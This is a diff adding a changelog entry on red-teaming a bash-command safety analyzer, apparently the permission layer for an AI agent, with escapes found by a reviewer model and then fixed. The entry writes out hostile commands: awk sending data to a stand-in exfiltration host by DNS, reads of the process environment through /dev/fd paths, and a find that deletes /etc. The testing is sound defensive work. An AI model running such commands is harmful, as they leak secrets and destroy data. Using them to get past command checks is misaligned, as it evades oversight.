@@ -999,3 +999,13 @@ Costs: none.
 
 ## The sweeps are in the repo, 2026-11-22, see commit
 The three sweeps of runs A, B and C are now `test/sweeps/aliases.ts`, `words.ts` and `state.ts` (count and seed as arguments, exit 1 on a mismatch), described in AGENTS.md. They aren't part of `bun test`: each spawns thousands of Bash processes, so they're run by hand in WSL after a change to what they cover.
+
+## Round 75: the languages inside sed, awk and find (differential), 2026-11-22, see commit
+The reviewer (Opus) generated 500 sed scripts from a grammar (addresses, blocks with every separator, labels, comments, `e`/`w`/`W`/`s///e|w` in every flag order), ran each for real in a sandbox with marker files, and compared with the analysis: no script that acted was allowed. It read `scanSed` against GNU sed 4.9's `match_slash`/`read_filename`, and `scanAwk` and find's parse. It ran findings 1 to 3 (gawk 5.2.1 on loopback only). 8 new escapes cases and one analyze case fail on 563b6c5.
+Confirmed and fixed:
+- `awk 1 /inet/tcp/0/example.com/80`, `awk 1 "/inet/tcp/0/$(whoami).exfil.example/80"` → allow with no network: gawk opens a socket for an input file of that name, under `--sandbox` too, and a host built from data leaks it by DNS with no program text to scan. → An awk operand that is, or may be, an `/inet` name is `network`.
+- `cat /dev/fd/../environ`, `sed -n p /dev/fd/../environ`, `awk 1 /dev/fd/../../self/environ`, `cd /dev/fd && cat ../environ` → allow, printing the environment: the path folded to `/dev/environ`, but `/dev/fd` is `/proc/self/fd`. → A path ending in `environ` that leaves a link by `..` (`followsLinks`), or folds to `/dev/environ`, is the environment.
+- `find . ')' /etc -delete` → reads and deletes named only `.`: the spec stopped the starting points at a `)` or `,` after the first, where findutils takes them as paths anywhere among the starting points. The verdict already asked. → The loop reads them as paths.
+Rejected or left: mawk reading `>` before `=` as a redirection (no valid program found).
+Costs: none found; awk with an operand only known at run time already asked.
+Needs a decision: none.
